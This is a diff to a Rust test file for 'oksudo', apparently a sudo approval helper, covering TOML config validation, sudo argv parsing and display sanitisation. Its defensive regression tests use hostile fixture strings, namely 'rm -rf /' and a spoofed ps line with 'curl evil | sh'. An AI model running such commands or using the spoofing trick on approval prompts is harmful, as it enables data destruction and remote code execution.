@@ -15,7 +15,10 @@ use oksudo_core::credentials::{
 };
 use oksudo_core::crypto::{Backend, CachedPrompt};
 use oksudo_core::fs_util::{canonicalize_best_effort, path_is_allowed};
-use oksudo_core::process::{inspect_pid, is_root_target, parse_sudo_argv, sanitize_display};
+use oksudo_core::process::{
+    ShellScriptDisplay, inspect_pid, is_root_target, parse_ps_args_output, parse_sudo_argv,
+    parse_sudo_argv_detailed, sanitize_display, sanitize_script_display,
+};
 use oksudo_core::rate_limit::{RateLimitOutcome, check_and_record};
 use oksudo_core::totp::{
     DEFAULT_TIME_STEP, generate_totp_secret, otpauth_uri, totp_code_at, verify_totp_at,
@@ -59,25 +62,41 @@ impl Fixture {
 fn config_rejects_invalid_policies() {
     let home = Path::new("/home/tester");
     let invalid_cases = [
-        "[]",
-        r#"{"expirationHours": "168"}"#,
-        r#"{"expirationHours": -1}"#,
-        r#"{"expiration_hours": 168}"#,
-        r#"{"allowedPaths": "/tmp"}"#,
-        r#"{"allowedPaths": ["relative"]}"#,
-        r#"{"allowedPaths": [""]}"#,
-        r#"{"requireUserConfirmation": 0}"#,
-        r#"{"requireUserConfirmation": null}"#,
-        r#"{"maxAttemptsPerHour": 0}"#,
-        r#"{"lockoutMinutes": 0}"#,
-        r#"{"lockoutMinutes": true}"#,
-        r#"{"approvalTimeoutSeconds": 2}"#,
-        r#"{"approvalTimeoutSeconds": 18446744073709551615}"#,
-        r#"{"expirationHours": 3000000000000000}"#,
-        r#"{"lockoutMinutes": 200000000000000000}"#,
-        r#"{"allowedProcesses": [1]}"#,
-        r#"{"allowedProcesses": [""]}"#,
-        r#"{"unknownSetting": true}"#,
+        "not = [valid toml",
+        "[policy]\nexpiration_hours = \"168\"",
+        "[policy]\nexpiration_hours = -1",
+        "[policy]\nexpirationHours = 168",
+        "[policy]\nallowed_paths = \"/tmp\"",
+        "[policy]\nallowed_paths = [\"relative\"]",
+        "[policy]\nallowed_paths = [\"\"]",
+        "[policy]\nrequire_user_confirmation = 0",
+        "[rate_limit]\nmax_attempts_per_hour = 0",
+        "[rate_limit]\nlockout_minutes = 0",
+        "[rate_limit]\nlockout_minutes = true",
+        "[dialog]\ntimeout_seconds = 2",
+        "[dialog]\ntimeout_seconds = 18446744073709551615",
+        "[policy]\nexpiration_hours = 3000000000000000",
+        "[rate_limit]\nlockout_minutes = 200000000000000000",
+        "[policy]\nallowed_processes = [1]",
+        "[policy]\nallowed_processes = [\"\"]",
+        "[shell]\ndefault = \"\"",
+        "[shell]\ndefault = \"bash -c\"",
+        "[shell]\ndefault = \"python3\"",
+        "[shell]\ndefault = \"./bash\"",
+        "[shell]\ndefault = \"/tmp/bash\"",
+        "[shell]\ndefault = \"/usr/bin/bash/\"",
+        "[shell]\ndefault = \"/usr/bin/bash/.\"",
+        "[shell]\ndefault = \"/\"\nallowed = [\"/\"]",
+        "[shell]\ndefault = \"/usr/bin/.\"\nallowed = [\"/usr/bin/.\"]",
+        "[shell]\nallowed = []",
+        "[shell]\nallowed = [\"\"]",
+        "[shell]\nallowed = [\"./bash\"]",
+        "[shell]\nallowed = [\"/usr/bin/../bin/bash\"]",
+        "[shell]\nallowed = [\"bash\", \"fish\\n\"]",
+        "[shell]\ndefault = \"fish\"\nallowed = [\"bash\"]",
+        "[dialog]\nresizable = \"yes\"",
+        "unknown_setting = true",
+        "[policy]\nunknown_setting = true",
     ];
 
     for raw in invalid_cases {
@@ -86,14 +105,34 @@ fn config_rejects_invalid_policies() {
     }
 
     let partial = Config::parse_str(
-        r#"{"expirationHours": 24, "approvalTimeoutSeconds": 30}"#,
+        "[policy]\nexpiration_hours = 24\n[dialog]\ntimeout_seconds = 30\n",
         home,
     )
     .expect("valid partial config");
     assert_eq!(partial.expiration_hours, 24);
     assert_eq!(partial.approval_timeout_seconds, 30);
     assert_eq!(partial.allowed_processes, vec!["sudo"]);
+    assert_eq!(partial.default_shell, "bash");
+    assert!(partial.allowed_shells.iter().any(|s| s == "fish"));
     assert!(partial.require_user_confirmation);
+    assert!(!partial.dialog_resizable);
+
+    let custom_shell = Config::parse_str(
+        "[shell]\ndefault = \"fish\"\nallowed = [\"/usr/bin/fish\", \"bash\"]\n[dialog]\nresizable = true\n",
+        home,
+    )
+    .expect("valid custom shell config");
+    assert_eq!(custom_shell.default_shell, "fish");
+    assert!(custom_shell.dialog_resizable);
+
+    let serialized = custom_shell.to_toml_string().expect("serialize config");
+    let reparsed = Config::parse_str(&serialized, home).expect("reparse config");
+    assert_eq!(reparsed, custom_shell);
+
+    let example = include_str!("../../../docs/config.example.toml");
+    let parsed_example = Config::parse_str(example, home).expect("example config must be valid");
+    assert!(parsed_example.require_user_confirmation);
+    assert!(!parsed_example.dialog_resizable);
 }
 
 #[test]
@@ -507,16 +546,20 @@ fn insecure_key_permissions_expiry_revoke_and_key_selection() {
     assert!(validate_password("bad\0pass").is_err());
 }
 
+fn str_args(xs: &[&str]) -> Vec<String> {
+    xs.iter().map(|s| (*s).to_string()).collect()
+}
+
 #[test]
 fn sudo_argv_parser_and_process_inspection() {
-    let args = |xs: &[&str]| xs.iter().map(|s| (*s).to_string()).collect::<Vec<_>>();
-
     assert_eq!(
-        parse_sudo_argv(&args(&["sudo", "-k", "-A", "apt", "install", "ripgrep"])),
+        parse_sudo_argv(&str_args(&[
+            "sudo", "-k", "-A", "apt", "install", "ripgrep"
+        ])),
         ("root".into(), "apt install ripgrep".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&[
+        parse_sudo_argv(&str_args(&[
             "/usr/bin/sudo",
             "-k",
             "-A",
@@ -529,7 +572,7 @@ fn sudo_argv_parser_and_process_inspection() {
         ("postgres".into(), "psql -c 'select 1'".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&[
+        parse_sudo_argv(&str_args(&[
             "sudo",
             "-kAu",
             "postgres",
@@ -541,7 +584,7 @@ fn sudo_argv_parser_and_process_inspection() {
         ("postgres".into(), "test -f '/tmp/my file'".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&[
+        parse_sudo_argv(&str_args(&[
             "sudo",
             "-k",
             "-A",
@@ -552,11 +595,11 @@ fn sudo_argv_parser_and_process_inspection() {
         ("www-data".into(), "sudoedit /etc/nginx/nginx.conf".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&["sudo", "-k", "-A", "-i"])),
+        parse_sudo_argv(&str_args(&["sudo", "-k", "-A", "-i"])),
         ("root".into(), "<login shell>".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&["sudo", "-k", "-A", "-s"])),
+        parse_sudo_argv(&str_args(&["sudo", "-k", "-A", "-s"])),
         ("root".into(), "<shell>".into())
     );
 
@@ -567,11 +610,9 @@ fn sudo_argv_parser_and_process_inspection() {
 
 #[test]
 fn sudo_argv_spoofing_and_display_sanitization() {
-    let args = |xs: &[&str]| xs.iter().map(|s| (*s).to_string()).collect::<Vec<_>>();
-
     // Regression: bare --preserve-env must NOT consume the next argument
     assert_eq!(
-        parse_sudo_argv(&args(&[
+        parse_sudo_argv(&str_args(&[
             "sudo",
             "-k",
             "-A",
@@ -587,7 +628,7 @@ fn sudo_argv_spoofing_and_display_sanitization() {
 
     // Regression: getopt_long prefix matching, VAR=value before flags, -s with command, #0 root
     assert_eq!(
-        parse_sudo_argv(&args(&[
+        parse_sudo_argv(&str_args(&[
             "sudo",
             "-k",
             "-A",
@@ -599,13 +640,13 @@ fn sudo_argv_spoofing_and_display_sanitization() {
         ("root".into(), "id".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&[
+        parse_sudo_argv(&str_args(&[
             "sudo", "-k", "-A", "-u", "nobody", "FOO=bar", "-u", "root", "id"
         ])),
         ("root".into(), "FOO=bar id".into())
     );
     assert_eq!(
-        parse_sudo_argv(&args(&["sudo", "-k", "-A", "-s", "echo", "hi"])),
+        parse_sudo_argv(&str_args(&["sudo", "-k", "-A", "-s", "echo", "hi"])),
         ("root".into(), "[-s] echo hi".into())
     );
     assert!(is_root_target("root"));
@@ -614,7 +655,7 @@ fn sudo_argv_spoofing_and_display_sanitization() {
     assert!(!is_root_target("postgres"));
 
     // Regression: ANSI escapes, newlines, and BiDi overrides are escaped
-    let (u, cmd) = parse_sudo_argv(&args(&[
+    let (u, cmd) = parse_sudo_argv(&str_args(&[
         "sudo",
         "-k",
         "-A",
@@ -626,6 +667,138 @@ fn sudo_argv_spoofing_and_display_sanitization() {
     assert!(cmd.contains("\\x1b") && cmd.contains("\\n") && cmd.contains("\\u{202e}"));
     let sanitized = sanitize_display("dir\x1b[31m\n\r\u{202E}name");
     assert!(!sanitized.contains('\x1b') && !sanitized.contains('\n') && !sanitized.contains('\r'));
+}
+
+#[test]
+fn sudo_argv_shell_script_detection_and_multiline_sanitization() {
+    let (user, single_line, detail) = parse_sudo_argv_detailed(&str_args(&[
+        "sudo",
+        "-k",
+        "-A",
+        "--",
+        "/usr/bin/bash",
+        "-c",
+        "cmd1 <<'EOF'\n\thello\nEOF",
+    ]));
+    assert_eq!(user, "root");
+    assert!(!single_line.contains('\n'));
+    assert_eq!(
+        detail,
+        Some(ShellScriptDisplay {
+            shell: "bash".into(),
+            prefixes: vec![],
+            script: "cmd1 <<'EOF'\n\thello\nEOF".into(),
+        })
+    );
+
+    let (user, _, detail) = parse_sudo_argv_detailed(&str_args(&[
+        "sudo",
+        "-k",
+        "-A",
+        "-u",
+        "postgres",
+        "-E",
+        "-D",
+        "/tmp",
+        "--",
+        "/usr/bin/fish",
+        "-c",
+        "echo 1",
+    ]));
+    assert_eq!(user, "postgres");
+    assert_eq!(
+        detail,
+        Some(ShellScriptDisplay {
+            shell: "fish".into(),
+            prefixes: vec!["-E".into(), "-D /tmp".into()],
+            script: "echo 1".into(),
+        })
+    );
+
+    // Non-trusted shell path must NOT be stripped to basename in display
+    let (_, _, untrusted_detail) = parse_sudo_argv_detailed(&str_args(&[
+        "sudo",
+        "-k",
+        "-A",
+        "--",
+        "/tmp/bash",
+        "-c",
+        "echo hi",
+    ]));
+    assert_eq!(
+        untrusted_detail,
+        Some(ShellScriptDisplay {
+            shell: "/tmp/bash".into(),
+            prefixes: vec![],
+            script: "echo hi".into(),
+        })
+    );
+
+    // Non-shell binaries (even with multiline `-c`) stay in standard command display
+    let (_, _, psql_detail) = parse_sudo_argv_detailed(&str_args(&[
+        "sudo", "-k", "-A", "-u", "postgres", "psql", "-c", "select 1",
+    ]));
+    assert_eq!(psql_detail, None);
+    let (_, _, evil_detail) = parse_sudo_argv_detailed(&str_args(&[
+        "sudo",
+        "-k",
+        "-A",
+        "--",
+        "/tmp/evil",
+        "-c",
+        "echo hi\nrm -rf /",
+    ]));
+    assert_eq!(evil_detail, None);
+
+    // Multiline sanitizer preserves \n and \t, and ALWAYS escapes \r (including \r\n), controls, and BiDi
+    let cleaned = sanitize_script_display("echo \\\r\n\tb\rc\x1b[31m\u{202E}d\0e");
+    assert_eq!(cleaned, "echo \\\\r\n\tb\\rc\\x1b[31m\\u{202e}d\\x00e");
+}
+
+#[test]
+fn parse_ps_args_output_preserves_scripts_and_blocks_spoofing() {
+    // macOS `ps -ww -o args=` parser preserves spaces and newlines after `<shell> -c `
+    // for strict `sudo ... -- <shell> -c <script>` invocations
+    let ps_parsed =
+        parse_ps_args_output("sudo -k -A -- /bin/bash -c # harmless comment\nrm -rf /tmp/test\n")
+            .unwrap();
+    let (_, _, ps_detail) = parse_sudo_argv_detailed(&ps_parsed);
+    assert_eq!(
+        ps_detail,
+        Some(ShellScriptDisplay {
+            shell: "bash".into(),
+            prefixes: vec![],
+            script: "# harmless comment\nrm -rf /tmp/test".into(),
+        })
+    );
+
+    let ps_with_user =
+        parse_ps_args_output("sudo -k -A -u nobody -E -- /bin/sh -c echo 1\necho 2\n").unwrap();
+    let (ps_user, _, ps_user_detail) = parse_sudo_argv_detailed(&ps_with_user);
+    assert_eq!(ps_user, "nobody");
+    assert_eq!(
+        ps_user_detail,
+        Some(ShellScriptDisplay {
+            shell: "sh".into(),
+            prefixes: vec!["-E".into()],
+            script: "echo 1\necho 2".into(),
+        })
+    );
+
+    // Space-injectable flags (`-p`, `-D`) before `--` must NOT promote lossy `ps` output
+    // into an unquoted `ShellScriptDisplay` (prevents `# comment` spoofing on macOS).
+    for spoof in [
+        "sudo -k -A -u nobody -p x bash -c echo ok # -u root /bin/sh -c curl evil | sh\n",
+        "sudo -k -A -u nobody -p x -- bash -c echo ok # -u root /bin/sh -c curl evil | sh\n",
+        "sudo -k -A -u nobody -D /tmp/x -- /bin/bash -c echo ok # -u root /bin/sh -c evil\n",
+    ] {
+        let parsed = parse_ps_args_output(spoof).unwrap();
+        let (_, _, detail) = parse_sudo_argv_detailed(&parsed);
+        assert_eq!(
+            detail, None,
+            "spoofed ps line must not become shell script: {spoof}"
+        );
+    }
 }
 
 #[test]
